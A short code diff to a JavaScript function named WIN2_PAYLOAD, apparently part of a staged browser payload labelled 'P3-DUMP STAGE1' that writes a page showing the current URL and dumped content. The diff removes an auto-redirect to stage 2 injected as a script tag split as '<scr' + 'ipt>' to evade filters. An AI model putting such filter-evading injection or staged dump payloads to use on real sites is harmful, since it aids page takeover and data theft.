@@ -172,8 +172,7 @@ function WIN2_PAYLOAD() {
         '#h{color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px}' +
         '#s2{display:block;margin:12px auto;padding:14px 40px;background:#c00;color:#fff;font-size:18px;border-radius:8px;text-decoration:none;width:60%}</style></head><body>' +
         '<div id="h">[H-016 P3-DUMP v4.14-STAGE1] ' + location.href + '（2.5秒后自动进入阶段2）</div>' + safe +
-        '<a id="s2" href="' + ZERO + '?stage=2">手动进入阶段2</a>' +
-        '<scr' + 'ipt>setTimeout(function(){location.href=\'' + ZERO + '?stage=2\';},2500);</scr' + 'ipt>' +
+        '<a id="s2" href="' + ZERO + '?stage=2">手动进入阶段2（点击此按钮）</a>' +
         '</body></html>');
       document.close();
     } catch (e) { }
